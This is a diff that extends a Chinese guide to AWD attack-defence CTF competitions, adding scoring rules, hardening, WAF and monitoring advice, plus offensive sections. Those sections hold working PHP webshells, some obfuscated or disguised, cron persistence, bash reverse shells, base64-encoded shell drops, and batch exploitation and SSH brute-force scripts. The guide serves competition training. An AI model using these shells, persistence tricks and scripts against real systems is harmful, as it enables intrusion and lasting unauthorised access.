@@ -4,7 +4,7 @@
 
 ![AWD-Guide](https://socialify.git.ci/AabyssZG/AWD-Guide/image?description=1&font=Bitter&forks=1&language=1&logo=https%3A%2F%2Favatars.githubusercontent.com%2Fu%2F54609266%3Fv%3D4&owner=1&pattern=Solid&stargazers=1&theme=Dark)
 
-**手册版本号：V1.2.2-2023/10/21**
+**手册版本号：V1.3.1-2026/12/20**（2026/12/20 联网补充：新增计分规则与Check机制、赛前准备与团队分工、后门查杀与文件监控、流量监控与日志分析、WAF部署、防火墙加固、WebShell隐藏、权限维持进阶、批量自动化拿Flag、比赛策略与心态等章节）
 
 这是一本能让你从零开始学习AWD并深入AWD的手册，我也会根据经验和需求逐步完善相关内容。如果你要参加AWD相关比赛，相信本项目能给你带来帮助~
 
@@ -32,6 +32,34 @@
 - 赛前准备环节：我们会分配到多个靶机服务器，通常是分配给我们 `SSH` 或者 `VNC` 的用户名和密码，还有相关IP等信息
 - 安全加固环节：我们需要先自己去登录靶机服务器，进行30分钟的安全加固（源码备份/弱口令修改/代码审计和修复/漏洞修复等）
 - 自由攻击环节：安全加固时间过后，开始自由攻击环节，通过对别的队伍的靶机服务器进行攻击（弱口令/Web漏洞/系统漏洞等）获得Flag进行加分，对应队伍失分
+
+### 0.3# 计分规则与Check机制
+
+根据各大赛事的通用规则整理（不同比赛细则略有差异，以主办方规则为准）：
+
+- 各队伍一般都有相同的初始分数，Flag 在主办方设定下每隔一定时间刷新一轮（常见为5分钟一轮）
+- 攻击方拿到其他队伍的 Flag 并提交后加分，被拿 Flag 的队伍扣除相应分数，失分通常由得分队伍均分
+- 主办方会运行 Checker 程序定时检测各队 GameBox 服务的运行状态，若服务宕机或 Check 不通过则扣分，扣除的分值由 Check 正常的队伍均分
+- 一般每个队伍只分配一个低权限用户（非 root），加固涉及高权限操作时往往需要自行提权
+- Flag 的常见存放位置：系统根目录下 `/flag` 文件、向某台内网机器发送 HTTP 请求后返回的响应中、数据库中
+- 衍生赛制 AWDP（Attack With Defence Plus，静态攻防）：只防不攻或限定攻击目标，常见于部分线下赛事
+
+### 0.4# 赛前准备与团队分工
+
+赛前准备清单：
+
+- 硬件：网线、网线转接口、U盘（拷贝工具包）
+- 工具：Nmap、D盾、Seay代码审计工具、蚁剑/冰蝎、BurpSuite、 hydra、Wireshark、各类CMS漏洞POC/EXP合集
+- 脚本：WAF脚本、文件监控脚本、批量拿Webshell/批量交Flag/批量维持权限的自动化框架
+- 环境：提前更新好Kali、Metasploit，准备好常用提权EXP的编译版本
+
+常见团队分工（以3人队伍为例）：
+
+- Web手：负责代码审计、漏洞挖掘与修复
+- 攻击手：负责编写批量攻击脚本、权限维持、持续渗透
+- 防守手：负责系统加固、部署WAF、日志/流量/文件监控与应急响应
+
+一句话总结：**最好的防御就是攻击**，不做好安全加固就会被吊打；同时比赛非常考验手速与自动化能力。
 
 
 
@@ -436,6 +464,129 @@ ps -aux | grep www-data
 
 ```c
 kill ps -aux | grep www-data | grep apache2 | awk '{print $2}'
+```
+
+### 2.6# 查杀预留后门与文件监控
+
+#### 2.6.1 查杀预留后门
+
+AWD比赛的出题人通常会在源码中预留后门（甚至在 `index.php` 或Web根目录直接放一句话木马），第一时间查杀后门是防守的重中之重：
+
+- 将备份的源码下载到本地，使用 D盾 进行WebShell扫描查杀
+- 使用 Seay 等代码审计工具人工审计，重点排查 `eval/assert/system` 等危险函数调用
+- 注意：发现的后门不要只删自己靶机上的，可以记录下来用于攻击其他队伍（大家环境一样，后门路径和密码往往也一样）
+
+关键字查杀命令补充：
+
+```c
+find . -name '*.php' | xargs grep -n 'eval('
+find . -name '*.php' | xargs grep -n 'assert'
+find . -name '*.php' | xargs grep -n 'system('
+find /var/www/html -name "*.php" | xargs egrep 'assert|eval|phpinfo\(\)|base64_decode|shell_exec|passthru|file_put_contents'
+```
+
+#### 2.6.2 文件完整性监控
+
+部署文件监控脚本，实时检测Web目录的文件变动（新增WebShell、文件被篡改），发现异常自动隔离并还原。开源实现可参考 sqlmap 源码中的 `file_check.py` 思路：启动时对全站文件计算MD5并备份，循环比对，新文件移入隔离区、被修改文件用备份还原。
+
+运行示例：
+
+```c
+python file_check.py /var/www/html
+```
+
+注意事项：监控脚本要过滤自己正常修改的文件（设置"免死金牌"特征串），防止把正常业务文件误杀导致宕机被Check扣分。
+
+#### 2.6.3 清除alias后门
+
+防守方要警惕攻击方通过alias做的"假flag"干扰，同时也要检查自己环境是否被动过手脚：
+
+```bash
+alias cat="echo nothing"    //攻击方设置：让你cat /flag回显假内容
+unalias -a                  //防守方清除所有别名
+alias curl='echo fuckoff'   //攻击方设置：让你curl读不到flag
+```
+
+### 2.7# 流量监控与日志分析
+
+#### 2.7.1 抓流量
+
+在比赛中抓取本机Web流量非常重要：即使自己没找到漏洞，也可以通过分析别人打过来的流量，获取对方的攻击Payload进行"反打"
+
+```c
+sudo tcpdump -s 0 -w flow.pcap port 80     //抓取80端口完整数据包
+//然后用scp写脚本实时把流量包拷贝到本地，用Wireshark分析
+```
+
+PHP版简易流量记录（在公共入口文件中包含）：
+
+```php
+<?php
+date_default_timezone_set('Asia/Shanghai');
+$ip = $_SERVER["REMOTE_ADDR"];
+$filename = $_SERVER['PHP_SELF'];
+$parameter = $_SERVER["QUERY_STRING"];
+$time = date('Y-m-d H:i:s',time());
+$logadd = '来访时间：'.$time.'-->'.'访问链接：'.'http://'.$ip.$filename.'?'.$parameter."\r\n";
+$fh = fopen("log.txt", "a");
+fwrite($fh, $logadd);
+fclose($fh);
+?>
+```
+
+针对PHP的Web流量抓取分析工具： [wupco/weblogger](https://github.com/wupco/weblogger)
+
+#### 2.7.2 日志分析
+
+```c
+tailf /var/log/apache2/access.log     //命令行动态查看访问日志
+```
+
+日志分析重点过滤返回码为200的可疑请求（大概率是攻击成功的记录），从中提取攻击路径和Payload。可借助工具：LogForensics（腾讯实验室）、web日志取证分析工具等。
+
+### 2.8# WAF部署
+
+WAF的核心作用有两个：
+
+1. **分析流量**：别人攻击我们时，可以看到对方的攻击方式，即使自己找不到攻击点也能"抄作业"反打
+2. **直接防御**：类似防火墙拦截攻击请求
+
+**重要注意事项**：
+
+- 有些比赛不允许上通用WAF，Check机制可能会检测到WAF过滤的参数导致判定宕机，部署前务必确认赛事规则
+- WAF过滤内容一定要少而精，上完WAF必须立即检查服务是否可用、页面是否完整
+- 部署方式：在要保护的PHP文件中 `include './waf.php'`，或在全局配置文件（如config.php）中包含以保护所有页面
+
+常用开源WAF项目：
+
+- AWD_PHP_WAF：[https://github.com/NonupleBroken/AWD_PHP_WAF](https://github.com/NonupleBroken/AWD_PHP_WAF)
+
+```c
+//上WAF（给全站PHP文件批量插入include）
+find . -path ./waffffff -prune -o -type f -name "*.php" -print | xargs sed -i "s/<?php/<?php include_once(\"\/var\/www\/html\/waffffff\/waf.php\");/g"
+//下WAF（移除）
+find . -path ./waffffff -prune -o -type f -name "*.php" -print | xargs sed -i "s/<?php include_once(\"\/var\/www\/html\/waffffff\/waf.php\");/<?php/g"
+```
+
+- CTF-WAF：[https://github.com/sharpleung/CTF-WAF](https://github.com/sharpleung/CTF-WAF)
+- awd-watchbird（通防WAF，支持流量转发和替换Flag）：[https://github.com/leohearts/awd-watchbird](https://github.com/leohearts/awd-watchbird)
+
+```c
+php watchbird.php --install /var/www/html   //安装，使每个PHP页面包含WAF
+//之后在任意PHP页面访问 ?watchbird=ui 进入WAF配置页面设置密码
+```
+
+- AoiAWD（图形化AWD防御系统）：[https://github.com/DasSecurity-HatLab/AoiAWD](https://github.com/DasSecurity-HatLab/AoiAWD)
+
+### 2.9# 防火墙规则加固
+
+利用iptables快速封禁非必要端口（只放行SSH和Web端口），可以有效杀掉预留后门和异常连接：
+
+```c
+iptables -A INPUT -p tcp --dport 80 -j ACCEPT
+iptables -A INPUT -p tcp --dport 22 -j ACCEPT
+iptables -A INPUT -p tcp --dport 21 -j ACCEPT
+iptables -A INPUT -j DROP      //其余全部丢弃
 ```
 
 
@@ -920,6 +1071,173 @@ cat /etc/shadow
 - CVE-2019-1322
 - MS17-017（整型溢出漏洞）
 
+### 3.4# WebShell隐藏技巧
+
+普通Shell很容易被发现删除，可以采用以下姿势隐藏：
+
+#### 3.4.1 文件名隐藏
+
+```bash
+# 命名为 .shell.php（以点开头，ls默认不显示，需要 ls -al 才能看到）
+mv shell.php .shell.php
+
+# 命名为 -shell.php（rm删除时会被当成参数报错，无法直接删除）
+rm -shell.php
+# rm：无效选项 -- s
+# 防守方需要用 rm ./-shell.php 才能删除
+```
+
+#### 3.4.2 变形Shell
+
+```php
+<?php ($_=@$_GET[2]).@$_($_POST[1])?>          //连接方式：shell.php?2=assert，密码是1
+
+<?php
+if(md5($_POST['pass'])=='d8d1a1efe0134e2530f503028a825253')
+@eval($_POST['cmd']);                          //MD5校验马，密码难被破解
+?>
+
+<?php
+echo 'hello';                                   //伪装成正常页面输出
+if(md5($_POST['pass'])=='d8d1a1efe0134e2530f503028a825253')
+if (@$_SERVER['HTTP_USER_AGENT'] == 'flag'){
+    $test= 'flag';
+    header("flag:$test");                       //通过header返回flag，页面无异常
+}
+?>
+```
+
+#### 3.4.3 软链接读Flag
+
+```bash
+ln -s /flag /var/www/html/css/flag.css
+# 访问 url/css/flag.css 即可直接读取flag，无需命令执行
+```
+
+### 3.5# 权限维持进阶
+
+预留后门的权限维持特别重要：不要急着拿flag，往后每一轮预留后门都会被各队逐渐清除，谁维持的权限多谁就能持续得分。
+
+#### 3.5.1 Crontab定时任务维持
+
+```bash
+# 使用定时任务每分钟写一次马
+system('echo "* * * * * echo \"<?php if(md5(\$_POST[pass])==\'xxx\'){@eval(\$_POST[1]);}\" > /var/www/html/.index.php\n* * * * * chmod 777 /var/www/html/.index.php" | crontab;whoami');
+
+# 使用定时任务自动提交flag（每5分钟一轮）
+*/5 * * * * curl http://提交地址/submit_flag/ -d 'flag='$(cat /flag)'&token=你的token'
+
+# 使用定时任务反弹shell
+bash -c 'bash -i >& /dev/tcp/你的IP/端口 0>&1'
+```
+
+#### 3.5.2 反弹Shell
+
+```bash
+bash -i >& /dev/tcp/192.168.1.100/6666 0>&1     //靶机上执行
+nc -l -p 6666                                    //本机监听
+```
+
+#### 3.5.3 SSH弱口令批量利用（paramiko）
+
+如果发现各队SSH是默认/相同口令，第一时间批量利用并修改：
+
+```python
+#-*- coding:utf-8 -*-
+import paramiko
+
+def ssh_base_pwd(ip, port, username, passwd, cmd='cat /flag'):
+    ssh = paramiko.SSHClient()
+    ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+    ssh.connect(hostname=ip, port=int(port), username=username, password=passwd)
+    stdin, stdout, stderr = ssh.exec_command(cmd)
+    result = stdout.read()
+    if not result:
+        result = stderr.read()
+    ssh.close()
+    return result.decode()
+
+print(ssh_base_pwd('192.168.1.137', '22', 'root', '123456'))
+# 配合threading+queue可实现C段批量执行
+```
+
+### 3.6# 批量自动化拿Flag与提交
+
+AWD每轮只有几分钟，手动一个个打根本来不及，**自动化是核心竞争力**。
+
+#### 3.6.1 批量利用后门拿Flag
+
+```python
+# coding: UTF-8
+import requests
+
+url_head = "http://192.168.182.130:"
+path = "/include/shell.php"
+passwd = "admin_ccmd"
+payload = {passwd: 'system(\'cat /flag\');'}
+flaglist = []
+
+for port in range(8801, 8810):
+    url = url_head + str(port) + path
+    try:
+        res = requests.post(url, payload, timeout=2)
+        print(url, res.text)
+        flaglist.append(res.text)
+    except:
+        print(url + " fail")
+```
+
+#### 3.6.2 拿Flag并自动提交
+
+先用Burp抓一次手动提交Flag的包，确定提交接口、请求格式（一般是JSON）和Token，然后写脚本循环批量提交：
+
+```python
+# coding: UTF-8
+import requests
+import json
+
+flagadd = "http://192.168.182.130:8801/api/flag"   #提交flag的地址
+headers = {
+    'User-Agent': 'Mozilla/5.0',
+    'Content-Type': 'application/json;charset=utf-8',
+    'Authorization': '你的token',
+}
+
+for flag in flaglist:
+    body = {"flag": flag.strip()}
+    res = requests.post(flagadd, headers=headers, data=json.dumps(body))
+    print(res.text)
+```
+
+小技巧：嫌写脚本麻烦的话，可以把flag存入列表，用Burp的Intruder爆破模块实现批量提交（注意 `{}` 可能被URL编码导致flag错误）。
+
+#### 3.6.3 通过命令执行批量写马
+
+```bash
+# Linux下写shell的多种方式
+echo "<?php @eval(\$_POST[123]); ?>" > webshell.php
+echo PD9waHAgQGV2YWwoJF9QT1NUWzEyM10pOyA/Pg==|base64 -d > webshell.php      #base64绕过
+echo 3c3f706870206576616c28245f504f53545b3132335d293b203f3e|xxd -r -ps > webshell.php  #xxd绕过
+
+# Windows下写shell
+echo ^<?php eval($^_POST[123]); ?^> > webshell.php
+```
+
+```php
+// 代码执行漏洞写马
+?code=fputs(fopen('./webshell.php','w'),'<?php @eval($_POST[123]);?>');
+?code=file_put_contents('webshell.php', '<?php @eval($_POST[123]); ?>');
+```
+
+### 3.7# 比赛策略与心态
+
+- **预留后门先用再删**：发现自己靶机的预留后门后，先利用它打别的队伍，再删除自己机器上的；被种shell同理，路径密码大家都一样，意味着别的队也可能被种
+- **被打不慌张**：发现自己被打时，先还原备份（记得备份当前状态），然后分工查看流量和日志，找出对方Payload进行反打
+- **优势局拖人下水**：处于微弱优势时，可以利用手中其他队的Webshell进行干扰，把竞争对手拖下水
+- **干扰战术**：可以向其他队伍发送大量垃圾请求混淆视听，增加对方日志分析的难度（注意遵守比赛规则，DoS类攻击通常被禁止）
+- **修复优先级**：能修复的尽量修复；不能修复的先注释危险代码（如对危险函数直接 `die()`），保证站点不宕机——Check不过扣分往往比被拿flag更伤
+- **心态放平**：被打是常态，心态崩了就基本宣布失败；比赛比的不只是技术，还有体力、手速和团队配合
+
 
 
 ## 4# 参考链接
@@ -931,6 +1249,19 @@ cat /etc/shadow
 - [https://www.exploit-db.com/](https://www.exploit-db.com/)
 - [http://www.bugscan.net/source/template/vulns/](http://www.bugscan.net/source/template/vulns/)
 - [https://xz.aliyun.com/t/12687](https://xz.aliyun.com/t/12687)
+
+### 4.1# 本次补充内容参考来源
+
+- [浅谈AWD攻防赛的生存攻略 - 先知社区](https://xz.aliyun.com/news/10856)
+- [信息安全管理与评估AWD混战攻略 - 腾讯云](https://cloud.tencent.com/developer/article/2580283)
+- [CTF线下赛AWD攻防准备 - CN-SEC中文网](https://cn-sec.com/archives/559028.html)
+- [AWD竞赛从0到1 - 看雪论坛](https://bbs.kanxue.com/thread-277225.htm)
+- [聊聊AWD攻防赛流程及准备经验](https://www.chuanpuyun.com/article/1675.html)
+- [AWD型CTF比赛小技巧总结](https://c0d3p1ut0s.github.io/AWD%E5%9E%8BCTF%E6%AF%94%E8%B5%9B%E5%B0%8F%E6%8A%80%E5%B7%A7%E6%80%BB%E7%BB%93/)
+- [admintony/Prepare-for-AWD - AWD脚本合集](https://github.com/admintony/Prepare-for-AWD)
+- [NEFU-NSI/awd-script - 批量攻击并提交flag框架](https://github.com/NEFU-NSI/awd-script)
+- [leohearts/awd-watchbird - AWD通防WAF](https://github.com/leohearts/awd-watchbird)
+- [DasSecurity-HatLab/AoiAWD - 图形化AWD防御系统](https://github.com/DasSecurity-HatLab/AoiAWD)
 
 
 
